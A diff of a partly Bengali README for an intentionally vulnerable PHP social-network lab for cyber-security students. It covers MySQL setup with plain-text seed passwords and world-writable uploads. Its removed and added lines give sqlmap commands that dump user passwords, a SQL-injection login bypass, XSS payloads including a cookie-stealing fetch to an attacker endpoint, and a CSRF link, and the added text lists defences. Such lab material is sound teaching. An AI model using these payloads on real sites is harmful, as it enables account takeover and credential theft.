@@ -1,7 +1,8 @@
 # Cyber Security Lab - Vulnerable Social Network
 
+
 ## 📌 Overview
-এই ল্যাব প্রজেক্টটি একটি ডেমো সোশ্যাল নেটওয়ার্ক যেখানে **SQL Injection**, **XSS**, এবং **CSRF** এর মতো সাধারণ ওয়েব অ্যাটাক টেস্ট করা যাবে।  
+এই ল্যাব প্রজেক্টটি একটি ডেমো সোশ্যাল নেটওয়ার্ক যেখানে **SQL Injection**, **XSS**, এবং **CSRF** এর মতো সাধারণ ওয়েব অ্যাটাক টেস্ট করা যাবে।
 এটি মূলত সাইবার সিকিউরিটি স্টুডেন্টদের জন্য একটি প্র্যাকটিস এনভায়রনমেন্ট।
 
 ---
@@ -12,99 +13,134 @@
 sudo mysql -u root -p
 SHOW DATABASES;
 CREATE DATABASE IF NOT EXISTS mintu;
-CREATE USER 'mintu'@'localhost' IDENTIFIED BY 'mintu123';
 GRANT ALL PRIVILEGES ON mintu.* TO 'mintu'@'localhost';
 FLUSH PRIVILEGES;
+
 
 sudo mysql -u root -p << 'EOF'
 -- ১. ডাটাবেজ তৈরি এবং পারমিশন নিশ্চিত করা
 CREATE DATABASE IF NOT EXISTS mintu;
-CREATE USER IF NOT EXISTS 'mintu'@'localhost' IDENTIFIED BY 'mintu123';
 GRANT ALL PRIVILEGES ON mintu.* TO 'mintu'@'localhost';
 FLUSH PRIVILEGES;
 
 USE mintu;
 
--- ২. Fresh Reset
+-- ২. পুরনো টেবিল থাকলে মুছে ফেলা (যাতে নতুন করে তৈরি হয়)
 DROP TABLE IF EXISTS comments;
-DROP TABLE IF EXISTS likes;
 DROP TABLE IF EXISTS posts;
 DROP TABLE IF EXISTS users;
 
--- ৩. Users Table
+-- ৩. users টেবিল তৈরি
 CREATE TABLE users (
     id INT AUTO_INCREMENT PRIMARY KEY,
-    username VARCHAR(50) NOT NULL UNIQUE,
-    password VARCHAR(255) NOT NULL, -- Vulnerable: Plain text storage
-    bio TEXT NULL
-);
-
--- ৪. Posts Table
-CREATE TABLE posts (
-    id INT AUTO_INCREMENT PRIMARY KEY,
-    user_id INT NOT NULL,
-    username VARCHAR(50) NOT NULL,
-    content TEXT NOT NULL,
+    username VARCHAR(50) UNIQUE NOT NULL,
+    password VARCHAR(255) NOT NULL,
+    email VARCHAR(100),
+    bio TEXT,
+    profile_pic VARCHAR(255) DEFAULT 'default.jpg',
     created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
 );
 
--- ৫. Likes Table
-CREATE TABLE likes (
+-- ৪. posts টেবিল তৈরি
+CREATE TABLE posts (
     id INT AUTO_INCREMENT PRIMARY KEY,
-    post_id INT NOT NULL,
-    user_id INT NOT NULL
+    user_id INT NOT NULL,
+    content TEXT NOT NULL,
+    image VARCHAR(255),
+    created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP,
+    FOREIGN KEY (user_id) REFERENCES users(id) ON DELETE CASCADE
 );
 
--- ৬. Comments Table
+-- ৫. comments টেবিল তৈরি
 CREATE TABLE comments (
     id INT AUTO_INCREMENT PRIMARY KEY,
     post_id INT NOT NULL,
-    username VARCHAR(50) NOT NULL,
-    comment TEXT NOT NULL
+    user_id INT NOT NULL,
+    comment TEXT NOT NULL,
+    created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP,
+    FOREIGN KEY (post_id) REFERENCES posts(id) ON DELETE CASCADE,
+    FOREIGN KEY (user_id) REFERENCES users(id) ON DELETE CASCADE
 );
 
--- ⁷. Seed Data
-INSERT INTO users (id, username, password, bio) VALUES 
-(1, 'admin', 'admin123', 'I am the boss of this network.'),
-(2, 'victim_user', 'password123', 'Just a regular user enjoying social media.'),
-(3, 'mintu_cyber', 'securepass', 'Cyber Security Student & Lab Tester.');
+-- ৭. টেস্ট পোস্ট এবং কমেন্ট ঢোকানো
+INSERT INTO posts (user_id, content) VALUES 
+(1, 'Hello everyone! This is my first post.'),
+(2, 'Welcome to Cyber Security Lab!'),
+(1, 'Testing SQL Injection here...');
 
-INSERT INTO posts (user_id, username, content) VALUES 
-(1, 'admin', 'Welcome to the official Cyber Security Lab Social Network! Report bugs to me.'),
-(2, 'victim_user', 'Hello everyone! Does anyone know when the lab final exam starts?');
+INSERT INTO comments (post_id, user_id, comment) VALUES 
+(1, 2, 'Nice post!'),
+(2, 1, 'Thanks admin!');
 
-INSERT INTO comments (post_id, username, comment) VALUES 
-(1, 'victim_user', 'Great initiative, admin!'),
-(2, 'admin', 'Check the official notice board for exam dates.');
+-- ৮. টেবিলগুলো চেক করা
+SHOW TABLES;
+SELECT * FROM users;
+
 EOF
 
-
-# ডাটাবেজ লিস্ট
-sqlmap -u "http://localhost/labproject/mysocial/profile.php?id=4" --dbs --batch
-
-# Users টেবিলের কলাম বের করা
-sqlmap -u "http://localhost/labproject/mysocial/profile.php?id=4" -D mintu -T users --columns --batch
-
-# Users টেবিলের ডাটা ডাম্প করা
-sqlmap -u "http://localhost/labproject/mysocial/profile.php?id=4" -D mintu -T users -C bio,id,password,username --dump --batch
-<script>alert('Comment XSS Works!')</script>
-<script>window.location.href="https://www.bubt.edu.bd/"</script>
-<script>alert(document.cookie)</script>
-
-<script>
-fetch("http://localhost/labproject/attacker/steal.php?cookie=" + document.cookie);
-</script>
-sudo chown -R www-data:www-data /var/www/html/labproject/attacker
-sudo chown -R www-data:www-data /var/www/html/labproject/mysocial
-sudo chmod -R 755 /var/www/html/labproject/attacker
-sudo chmod -R 755 /var/www/html/labproject/mysocial
-
+sudo chown -R www-data:www-data /var/www/html/cyber_lab
+sudo chmod -R 755 /var/www/html/cyber_lab
+sudo chmod -R 777 /var/www/html/cyber_lab/uploads
 
 
 ---
 
-এখন এই `README.md` ফাইলটি আপনার প্রজেক্ট ফোল্ডারে রেখে দিলে অন্য কেউও সহজে বুঝতে পারবে কীভাবে সেটআপ ও টেস্ট করতে হবে।           
+## 🚀 Attack Examples
 
-আপনি চাইলে আমি এটাকে আরও **ফ্লোচার্ট ভিজ্যুয়াল** আকারে সাজিয়ে দিতে পারি, যাতে README তে গ্রাফিকাল ডেমোও থাকে। সেটা চান?
+### 1️⃣ SQL Injection
+লগইন ফর্মে নিচের পেলোড দিলে অথেন্টিকেশন বাইপাস করা যায়:
 
-#happy coding
+' OR '1'='1' --
+
+
+sqlmap দিয়ে ডাটাবেজ ডাম্প:
+
+sqlmap -u "http://localhost/cyber_lab/profile.php?id=1" --dbs
+sqlmap -u "http://localhost/cyber_lab/profile.php?id=1" -D mintu -T users -C username,password --dump
+
+
+---
+
+### 2️⃣ XSS (Cross-Site Scripting)
+পোস্ট বক্সে নিচের স্ক্রিপ্ট দিলে XSS অ্যাটাক হয়:
+
+<script>alert('XSS Attack!')</script>
+<img src=x onerror=alert(document.cookie)>
+
+
+---
+
+### 3️⃣ CSRF (Cross-Site Request Forgery)
+ভিক্টিমকে নিচের লিংকে ক্লিক করালে তার অ্যাকাউন্ট থেকে পোস্ট হয়ে যাবে:
+
+http://localhost/cyber_lab/post.php?content=Hacked_by_CSRF
+
+
+---
+
+## 🛡️ Defense (How to Fix)
+
+- **SQL Injection Fix:** Prepared Statements ব্যবহার করতে হবে।
+- **XSS Fix:** `htmlspecialchars()` দিয়ে আউটপুট এস্কেপ করতে হবে।
+- **CSRF Fix:** CSRF Token ব্যবহার করতে হবে।
+
+---
+
+## 📂 Project Structure
+
+cyber_lab/
+├── config.php
+├── index.php
+├── login.php
+├── register.php
+├── profile.php
+├── post.php
+├── logout.php
+└── uploads/
+
+
+---
+
+## ⚠️ Disclaimer
+এই প্রজেক্টটি শুধুমাত্র **শিক্ষামূলক উদ্দেশ্যে** তৈরি।  
+এটি কোনো রিয়েল ওয়েবসাইটে ব্যবহার করা যাবে না।
